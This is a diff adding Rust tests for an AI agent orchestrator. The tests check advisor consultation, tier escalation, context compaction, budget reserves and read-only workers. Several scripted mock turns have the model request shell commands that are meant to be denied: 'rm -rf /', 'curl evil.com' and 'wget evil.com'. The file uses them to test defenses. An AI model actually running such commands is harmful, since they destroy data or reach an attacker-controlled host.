+        let advice = &reqs[2].messages[2].tool_results[0];
+        assert!(advice.ok);
+        assert_eq!(advice.output, "Keep it; ask the human first.");
+
+        assert!(has_event(&orch, &EventKind::AdvisorConsulted));
+        let spend = orch.budget().snapshot().per_actor_usd;
+        assert!(spend.contains_key("coordinator/advisor"));
+    }
+
+    #[tokio::test]
+    async fn auto_advisor_consults_once_instead_of_moving_the_loop_to_neon() {
+        let dir = tempdir().unwrap();
+        let config = OrchestratorConfig {
+            advisor: AdvisorMode::Auto,
+            ..OrchestratorConfig::default()
+        };
+        let denied = |id: &str, cmd: &str| {
+            reply(
+                "",
+                vec![call(id, "shell", json!({"action": "exec", "command": cmd}))],
+            )
+        };
+        let script = vec![
+            denied("1", "rm -rf /"),
+            denied("2", "curl evil.com"),
+            denied("3", "wget evil.com"),
+            reply(
+                "Stop running shell commands; read the file instead.",
+                Vec::new(),
+            ),
+            reply("Done without the shell.", Vec::new()),
+        ];
+        let (adapter, mut orch) = mk_orch(dir.path(), script, config);
+
+        let outcome = orch
+            .run_task(&TaskSpec::new("t-auto", "Recover"))
+            .await
+            .unwrap();
+        assert_eq!(
+            outcome.tier_trajectory,
+            vec![
+                ElementTier::Hydrogen,
+                ElementTier::Hydrogen,
+                ElementTier::Carbon,
+                ElementTier::Carbon,
+            ]
+        );
+        assert_eq!(outcome.advisor_calls, 1);
+
+        let reqs = adapter.recorded_requests();
+        assert_eq!(reqs[3].tier, ElementTier::Neon);
+        assert_eq!(reqs[3].messages.len(), 1);
+        assert_eq!(reqs[4].tier, ElementTier::Carbon);
+        assert!(
+            reqs[4]
+                .messages
+                .iter()
+                .any(|m| m.text.contains("advisor_consulted")
+                    && m.text.contains("read the file instead"))
+        );
+        assert!(
+            !has_event(&orch, &EventKind::TierEscalated) || {
+                // Only the Hydrogen -> Carbon step may be logged as an escalation.
+                orch.ledger()
+                    .entries()
+                    .iter()
+                    .filter(|e| e.kind == EventKind::TierEscalated)
+                    .all(|e| e.payload["to"] == json!("carbon"))
+            }
+        );
+    }
+
+    #[tokio::test]
+    async fn tool_output_is_clipped_and_old_output_is_dropped_from_later_requests() {
+        let dir = tempdir().unwrap();
+        for name in ["a.txt", "b.txt", "c.txt"] {
+            std::fs::write(dir.path().join(name), "x".repeat(30_000)).unwrap();
+        }
+        let config = OrchestratorConfig {
+            max_tool_output_chars: 1_000,
+            compact_after_chars: 1_500,
+            keep_recent_messages: 2,
+            ..OrchestratorConfig::default()
+        };
+        let read = |id: &str, path: &str| {
+            reply(
+                "",
+                vec![call(id, "fs", json!({"action": "read", "path": path}))],
+            )
+        };
+        let script = vec![
+            read("1", "a.txt"),
+            read("2", "b.txt"),
+            read("3", "c.txt"),
+            reply("Read all three.", Vec::new()),
+        ];
+        let (adapter, mut orch) = mk_orch(dir.path(), script, config);
+
+        let outcome = orch
+            .run_task(&TaskSpec::new("t-clip", "Read files"))
+            .await
+            .unwrap();
+        assert_eq!(outcome.status, TaskStatus::Completed);
+        assert!(outcome.saved_prompt_chars > 80_000);
+        assert_eq!(outcome.tool_events[0], "fs.read a.txt ok");
+        assert!(has_event(&orch, &EventKind::ContextCompacted));
+
+        let reqs = adapter.recorded_requests();
+        let sizes: Vec<usize> = reqs
+            .iter()
+            .map(|r| r.messages.iter().map(message_chars).sum())
+            .collect();
+        // Three 30k reads would put 90k characters in the last request; it carries under 4k.
+        assert!(sizes[3] < 4_000, "last request carried {} chars", sizes[3]);
+        let last = &reqs[3].messages;
+        assert!(
+            last[2].tool_results[0]
+                .output
+                .contains("dropped to save context")
+        );
+        assert!(last[6].tool_results[0].output.contains("chars elided"));
+        // Every tool is declared on every turn: the declared set never shrinks.
+        assert!(reqs.iter().all(|r| r.hydrated_tools.len() == 4));
+    }
+
+    #[tokio::test]
+    async fn last_turn_has_no_tools_and_prior_turns_are_replayed() {
+        let dir = tempdir().unwrap();
+        let script = vec![
+            reply(
+                "",
+                vec![call("1", "fs", json!({"action": "list", "path": "."}))],
+            ),
+            reply("Here is what I have.", Vec::new()),
+        ];
+        let (adapter, mut orch) = mk_orch(dir.path(), script, OrchestratorConfig::default());
+
+        let mut task = TaskSpec::new("t-last", "And now?");
+        task.max_turns = 2;
+        task.prior_turns = vec![
+            valence_core::PriorTurn {
+                from_user: true,
+                text: "Earlier question".to_owned(),
+            },
+            valence_core::PriorTurn {
+                from_user: false,
+                text: "Earlier answer".to_owned(),
+            },
+        ];
+        let outcome = orch.run_task(&task).await.unwrap();
+        assert_eq!(outcome.status, TaskStatus::Completed);
+        assert_eq!(outcome.answer, "Here is what I have.");
+
+        let reqs = adapter.recorded_requests();
+        assert_eq!(reqs[0].messages[0].text, "Earlier question");
+        assert_eq!(reqs[0].messages[1].role, Role::Model);
+        // No lineage header on a standalone task: the prompt is sent as written.
+        assert_eq!(reqs[0].messages[2].text, "And now?");
+        assert!(reqs[1].tools_disabled && !reqs[0].tools_disabled);
+        assert!(
+            reqs[1]
+                .messages
+                .iter()
+                .any(|m| m.text.contains("final_turn"))
+        );
+    }
+
+    #[tokio::test]
+    async fn a_loop_caught_on_hydrogen_is_held_at_carbon_after_the_consult() {
+        let dir = tempdir().unwrap();
+        let config = OrchestratorConfig {
+            advisor: AdvisorMode::Auto,
+            ..OrchestratorConfig::default()
+        };
+        let same_denied = |id: &str| {
+            reply(
+                "",
+                vec![call(
+                    id,
+                    "shell",
+                    json!({"action": "exec", "command": "rm -rf /"}),
+                )],
+            )
+        };
+        let script = vec![
+            same_denied("1"),
+            same_denied("2"),
+            reply("Stop repeating that command.", Vec::new()),
+            reply("Stopped.", Vec::new()),
+        ];
+        let (adapter, mut orch) = mk_orch(dir.path(), script, config);
+
+        let outcome = orch
+            .run_task(&TaskSpec::new("t-cycle", "Clean up"))
+            .await
+            .unwrap();
+        // The cycle rule fires on Hydrogen; the consult must still move the loop up one step.
+        assert_eq!(
+            outcome.tier_trajectory,
+            vec![
+                ElementTier::Hydrogen,
+                ElementTier::Hydrogen,
+                ElementTier::Carbon
+            ]
+        );
+        assert_eq!(adapter.recorded_requests()[2].tier, ElementTier::Neon);
+    }
+
+    #[tokio::test]
+    async fn asking_the_advisor_does_not_reset_the_error_streak() {
+        let dir = tempdir().unwrap();
+        let config = OrchestratorConfig {
+            advisor: AdvisorMode::OnDemand,
+            ..OrchestratorConfig::default()
+        };
+        let denied = |id: &str, cmd: &str| {
+            reply(
+                "",
+                vec![call(id, "shell", json!({"action": "exec", "command": cmd}))],
+            )
+        };
+        let script = vec![
+            denied("1", "rm -rf /"),
+            reply(
+                "",
+                vec![call("2", ADVISOR_TOOL, json!({"question": "Now?"}))],
+            ),
+            reply("Try something else.", Vec::new()),
+            denied("3", "curl evil.com"),
+            reply("Gave up on the shell.", Vec::new()),
+        ];
+        let (adapter, mut orch) = mk_orch(dir.path(), script, config);
+
+        orch.run_task(&TaskSpec::new("t-streak", "Recover"))
+            .await
+            .unwrap();
+        // Two tool errors with a consult in between still count as two in a row.
+        assert_eq!(adapter.recorded_requests()[4].tier, ElementTier::Carbon);
+    }
+
+    #[tokio::test]
+    async fn a_read_only_fork_worker_cannot_write() {
+        let dir = tempdir().unwrap();
+        let write = call(
+            "1",
+            "fs",
+            json!({"action": "write", "path": "advice.txt", "content": "x"}),
+        );
+        let script = vec![reply("", vec![write]), reply("Advice only.", Vec::new())];
+        let (_, mut orch) = mk_orch(dir.path(), script, OrchestratorConfig::default());
+
+        let advisor = vec!["advisor".to_owned()];
+        let report = orch
+            .fork_named_workers(
+                "parent-ro",
+                vec![TaskSpec::new("s1", "Advise")],
+                &advisor,
+                &advisor,
+            )
+            .await
+            .unwrap();
+        assert_eq!(report.worker_outcomes[0].answer, "Advice only.");
+        assert!(!dir.path().join("advice.txt").exists());
+        assert!(has_event(&orch, &EventKind::ToolDenied));
+    }
+
+    #[tokio::test]
+    async fn compaction_keeps_advice_and_an_empty_review_approves() {
+        let long = "x".repeat(500);
+        let result = |name: &str| ToolResult {
+            call_id: name.to_owned(),
+            name: name.to_owned(),
+            ok: true,
+            output: long.clone(),
+            images: Vec::new(),
+        };
+        let mut turns = vec![
+            Message {
+                role: Role::Tool,
+                text: String::new(),
+                tool_calls: Vec::new(),
+                tool_results: vec![result(ADVISOR_TOOL), result("fs")],
+            },
+            Message::text(Role::User, "newest"),
+        ];
+        assert!(compact_history(&mut turns, 1) > 0);
+        assert_eq!(turns[0].tool_results[0].output, long);
+        assert!(turns[0].tool_results[1].output.contains("dropped"));
+
+        let dir = tempdir().unwrap();
+        let script = vec![
+            reply("", Vec::new()),
+            reply("\n\nAPPROVE\n- fine", Vec::new()),
+        ];
+        let (_, mut orch) = mk_orch(dir.path(), script, OrchestratorConfig::default());
+        for _ in 0..2 {
+            let review = orch
+                .review_answer(
+                    "advisor",
+                    &ModelChoice::default(),
+                    "risks",
+                    "Task",
+                    "Answer",
+                )
+                .await
+                .unwrap();
+            assert!(review.approved, "{:?}", review.notes);
+        }
+    }
+
+    #[tokio::test]
+    async fn low_budget_forces_the_answer_turn_instead_of_tripping_the_breaker() {
+        let dir = tempdir().unwrap();
+        let list = || vec![call("1", "fs", json!({"action": "list", "path": "."}))];
+        let turn_cost = reply("", Vec::new())
+            .usage
+            .cost_usd(ElementTier::Hydrogen.default_rates());
+        // Room for three turns, half of it reserved: after one tool turn the reserve is all
+        // that is left, so turn two must be the answer.
+        let config = OrchestratorConfig {
+            budget_limit: BudgetLimit {
+                max_usd: turn_cost * 3.0,
+                max_total_tokens: 1_000_000,
+            },
+            final_answer_reserve: 0.7,
+            ..OrchestratorConfig::default()
+        };
+        let script = vec![
+            reply("", list()),
+            reply("Ran low. Found one file.", Vec::new()),
+            reply("", list()),
+        ];
+        let (adapter, mut orch) = mk_orch(dir.path(), script, config);
+
+        let outcome = orch
+            .run_task(&TaskSpec::new("t-reserve", "List things"))
+            .await
+            .unwrap();
+        assert_eq!(outcome.status, TaskStatus::Completed);
+        assert_eq!(outcome.answer, "Ran low. Found one file.");
+        assert_eq!(outcome.turns_executed, 2);
+        assert!(outcome.total_cost_usd <= turn_cost * 3.0);
+        assert!(!has_event(&orch, &EventKind::BudgetHalted));
+        let reqs = adapter.recorded_requests();
+        assert!(reqs[1].tools_disabled && !reqs[0].tools_disabled);
+        assert!(
+            reqs[1]
+                .messages
+                .iter()
+                .any(|m| m.text.contains("budget_low"))
+        );
+    }
+
+    #[tokio::test]
+    async fn expensive_turns_and_the_token_limit_also_bring_the_answer_turn_forward() {
+        // Three different folders: a repeated call would look like a loop and escalate.
+        let list = |path: &str| vec![call("1", "fs", json!({"action": "list", "path": path}))];
+        let usage = reply("", Vec::new()).usage;
+        let turn_usd = usage.cost_usd(ElementTier::Hydrogen.default_rates());
+        // Room for four turns and a little. The default share (15 %) is less than one turn,
+        // so only the reserve sized from the largest turn stops the fourth turn being a tool
+        // turn that leaves nothing for the answer.
+        let tight_usd = BudgetLimit {
+            max_usd: turn_usd * 4.2,
+            max_total_tokens: 1_000_000,
+        };
+        let tight_tokens = BudgetLimit {
+            max_usd: 100.0,
+            max_total_tokens: usage.total_tokens() * 42 / 10,
+        };
+        // No limit in USD: the reserve must not turn every second turn into the answer turn.
+        let no_usd_limit = BudgetLimit {
+            max_usd: f64::INFINITY,
+            max_total_tokens: 1_000_000,
+        };
+        for budget_limit in [tight_usd, tight_tokens, no_usd_limit] {
+            let unlimited = budget_limit.max_usd.is_infinite();
+            let dir = tempdir().unwrap();
+            std::fs::create_dir_all(dir.path().join("a/b")).unwrap();
+            let config = OrchestratorConfig {
+                budget_limit,
+                ..OrchestratorConfig::default()
+            };
+            let script = vec![
+                reply("", list(".")),
+                reply("", list("a")),
+                reply("", list("a/b")),
+                reply("Stopped in time.", Vec::new()),
+            ];
+            let (adapter, mut orch) = mk_orch(dir.path(), script, config);
+            let outcome = orch
+                .run_task(&TaskSpec::new("t-reserve-sized", "List things"))
+                .await
+                .unwrap();
+            assert_eq!(outcome.answer, "Stopped in time.");
+            assert_eq!(outcome.turns_executed, 4);
+            assert!(!has_event(&orch, &EventKind::BudgetHalted));
+            // The fourth turn was the forced answer turn, not a tool turn that got lucky.
+            let steered = |idx: usize| {
+                let reqs = adapter.recorded_requests();
+                reqs[idx]
+                    .messages
+                    .iter()
+                    .any(|m| m.text.contains("budget_low"))
+            };
+            assert!(!steered(1) && !steered(2) && steered(3) != unlimited);
+        }
+    }
+
+    /// Opt-in: needs `GEMINI_API_KEY` and `VALENCE_GEMINI_E2E=1`, and spends a few tokens. It
+    /// is the only check that the real API accepts the answer-turn request shape.
+    #[tokio::test]
+    async fn live_gemini_accepts_an_answer_turn_with_tools_switched_off() {
+        use valence_gemini::{Gemini4Adapter, GeminiApiMode};
+        let key = std::env::var("GEMINI_API_KEY").unwrap_or_default();
+        if key.is_empty() || std::env::var("VALENCE_GEMINI_E2E").is_err() {
+            eprintln!("skipped: set GEMINI_API_KEY and VALENCE_GEMINI_E2E=1 for the live call");
+            return;
+        }
+        let request = ModelRequest {
+            tier: ElementTier::Hydrogen,
+            thinking_level: ThinkingLevel::Low,
+            system_prefix: "Answer in one short sentence.".to_owned(),
+            prefix_fingerprint: String::new(),
+            messages: vec![Message::text(Role::User, "Say hello.")],
+            hydrated_tools: vec![advisor_schema()],
+            tools_disabled: true,
+            choice: ModelChoice::default(),
+        };
+        for mode in [GeminiApiMode::Interactions, GeminiApiMode::GenerateContent] {
+            let adapter = Gemini4Adapter::new(key.clone(), mode).unwrap();
+            let response = adapter.generate(&request).await.unwrap();
+            assert!(response.tool_calls.is_empty(), "{mode:?}");
+            assert!(!response.text.is_empty(), "{mode:?}");
+            eprintln!("ran: live answer turn accepted in {mode:?} mode");
+        }
+    }
+
+    #[tokio::test]
+    async fn forked_workers_share_the_tokens_that_are_left() {
+        let dir = tempdir().unwrap();
+        let list = || vec![call("1", "fs", json!({"action": "list", "path": "."}))];
+        // 3000 tokens for three workers. One reply is 1050 tokens, so each worker's share is
+        // used up by its first turn.
+        let config = OrchestratorConfig {
+            budget_limit: BudgetLimit {
+                max_usd: 100.0,
+                max_total_tokens: 3_000,
+            },
+            per_worker_budget: BudgetLimit {
+                max_usd: 100.0,
+                max_total_tokens: 500_000,
+            },
+            ..OrchestratorConfig::default()
+        };
+        let script = (0..9).map(|_| reply("", list())).collect();
+        let (adapter, mut orch) = mk_orch(dir.path(), script, config);
+        let subtasks = ["A", "B", "C"]
+            .map(|p| {
+                let mut task = TaskSpec::new(format!("s-{p}"), p);
+                task.max_turns = 3;
+                task
+            })
+            .to_vec();
+        orch.fork_workers("parent-tokens", subtasks).await.ok();
+        assert_eq!(adapter.recorded_requests().len(), 3);
+    }
+
+    #[tokio::test]
+    async fn a_paid_answer_with_a_stray_tool_call_on_the_answer_turn_is_kept() {
+        let dir = tempdir().unwrap();
+        let list = || vec![call("1", "fs", json!({"action": "list", "path": "."}))];
+        let turn_cost = reply("", Vec::new())
+            .usage
+            .cost_usd(ElementTier::Hydrogen.default_rates());
+        // One and a half turns of budget: turn two runs with tools off and trips the breaker.
+        let config = OrchestratorConfig {
+            budget_limit: BudgetLimit {
+                max_usd: turn_cost * 1.5,
+                max_total_tokens: 1_000_000,
+            },
+            ..OrchestratorConfig::default()
+        };
+        // The model answers and asks for a tool anyway.
+        let script = vec![reply("", list()), reply("Found one file.", list())];
+        let (adapter, mut orch) = mk_orch(dir.path(), script, config);
+
+        let outcome = orch
+            .run_task(&TaskSpec::new("t-stray", "List things"))
+            .await
+            .unwrap();
+        assert!(adapter.recorded_requests()[1].tools_disabled);
+        assert_eq!(outcome.answer, "Found one file.");
+        assert_eq!(outcome.status, TaskStatus::Completed);
+        assert!(has_event(&orch, &EventKind::BudgetHalted));
+    }
+
+    #[tokio::test]
+    async fn budget_trip_on_the_answering_turn_keeps_the_paid_answer() {
+        let dir = tempdir().unwrap();
+        let config = OrchestratorConfig {
+            budget_limit: BudgetLimit {
+                max_usd: 0.000_001,
+                max_total_tokens: 1_000_000,
+            },
+            ..OrchestratorConfig::default()
+        };
+        let (_, mut orch) = mk_orch(dir.path(), vec![reply("Paid answer.", Vec::new())], config);
+
+        let outcome = orch
+            .run_task(&TaskSpec::new("t-budget", "Answer"))
+            .await
+            .unwrap();
+        assert_eq!(outcome.answer, "Paid answer.");
+        assert!(has_event(&orch, &EventKind::BudgetHalted));
+        // The breaker is tripped: the next task is refused before any model call.
+        assert!(
+            orch.run_task(&TaskSpec::new("t-next", "More"))
+                .await
+                .is_err()
+        );
+    }
+
+    #[tokio::test]
+    async fn fork_keeps_other_results_and_spend_when_one_worker_fails() {
+        let dir = tempdir().unwrap();
+        // Two workers, one scripted reply: whichever worker runs second fails.
+        let script = vec![reply("Worker done", Vec::new())];
+        let (_, mut orch) = mk_orch(dir.path(), script, OrchestratorConfig::default());
+
+        let names = vec!["researcher".to_owned(), "verifier".to_owned()];
+        let report = orch
+            .fork_named_workers(
+                "parent-2",
+                vec![TaskSpec::new("s1", "A"), TaskSpec::new("s2", "B")],
+                &names,
+                &[],
+            )
+            .await
+            .unwrap();
+
+        let statuses: Vec<TaskStatus> = report.worker_outcomes.iter().map(|o| o.status).collect();
+        assert_eq!(statuses.len(), 2);
+        assert!(statuses.contains(&TaskStatus::Completed));
+        assert!(statuses.contains(&TaskStatus::Failed));
+        assert!(report.combined_cost_usd > 0.0);
+        let snapshot = orch.budget().snapshot();
+        assert!((snapshot.total_usd - report.combined_cost_usd).abs() < 1e-12);
+        // Ledger actors are the agent names, not worker-N.
+        assert!(
+            orch.ledger()
+                .entries()
+                .iter()
+                .any(|e| e.actor == "researcher")
+        );
+        assert_eq!(
+            orch.ledger().verify_chain().unwrap(),
+            orch.ledger().entries().len()
+        );
+    }
+
+    #[tokio::test]
+    async fn direct_computer_control_completes_in_one_turn_unless_done_false() {
+        struct MockComputerTool;
+        impl valence_tools::Tool for MockComputerTool {
+            fn descriptor(&self) -> valence_gemini::ToolDescriptor {
+                valence_gemini::ToolDescriptor {
+                    name: "computer".to_owned(),
+                    summary: "mock computer".to_owned(),
+                    actions: vec![
+                        "hotkey".to_owned(),
+                        "screenshot".to_owned(),
+                        "open_url".to_owned(),
+                    ],
+                }
+            }
+            fn schema(&self) -> ToolSchema {
+                ToolSchema {
+                    name: "computer".to_owned(),
+                    description: "mock computer".to_owned(),
+                    parameters: json!({"type": "object"}),
+                }
+            }
+            fn execute<'a>(
+                &'a self,
+                args: Value,
+                _sentinel: &'a Sentinel,
+            ) -> valence_tools::ToolFuture<'a> {
+                Box::pin(async move {
+                    let act = args.get("action").and_then(Value::as_str).unwrap_or("");
+                    Ok(valence_tools::ToolOutput::ok(format!("Executed: {act}")))
+                })
+            }
+        }
+
+        let dir = tempdir().unwrap();
+        let mut tools = ToolRegistry::new();
+        tools.register(MockComputerTool);
+        let frame = mk_frame(&tools);
+        let sentinel = Sentinel::for_workspace(dir.path()).unwrap();
+
+        // Direct control (`hotkey`) finishes in 1 turn without a follow-up model call.
+        let one_turn_adapter = Arc::new(valence_gemini::MockScriptedAdapter::new(vec![reply(
+            "Opened a new window.",
+            vec![ToolCall {
+                id: "c1".to_owned(),
+                name: "computer".to_owned(),
+                arguments: json!({"action": "hotkey", "keys": ["ctrl", "n"]}),
+            }],
+        )]));
+        let mut orch1 = Orchestrator::new(
+            one_turn_adapter,
+            sentinel.clone(),
+            tools.clone(),
+            frame.clone(),
+            EventLedger::in_memory(),
+            OrchestratorConfig::default(),
+        );
+        let out1 = orch1
+            .run_task(&TaskSpec::new("t-fast", "Open a new window"))
+            .await
+            .unwrap();
+        assert_eq!(out1.status, TaskStatus::Completed);
+        assert_eq!(out1.turns_executed, 1);
+        assert_eq!(out1.answer, "Opened a new window.");
+
+        // `done: false` proceeds to turn 2.
+        let two_turn_adapter = Arc::new(valence_gemini::MockScriptedAdapter::new(vec![
+            reply(
+                "",
+                vec![ToolCall {
+                    id: "c1".to_owned(),
+                    name: "computer".to_owned(),
+                    arguments: json!({"action": "open_url", "url": "https://example.com", "done": false}),
+                }],
+            ),
+            reply("Finished follow-up.", Vec::new()),
+        ]));
+        let mut orch2 = Orchestrator::new(
+            two_turn_adapter,
+            sentinel,
+            tools,
+            frame,
+            EventLedger::in_memory(),
+            OrchestratorConfig::default(),
+        );
+        let out2 = orch2
+            .run_task(&TaskSpec::new("t-two", "Open and verify"))
+            .await
+            .unwrap();
+        assert_eq!(out2.status, TaskStatus::Completed);
+        assert_eq!(out2.turns_executed, 2);
+        assert_eq!(out2.answer, "Finished follow-up.");
     }
 }
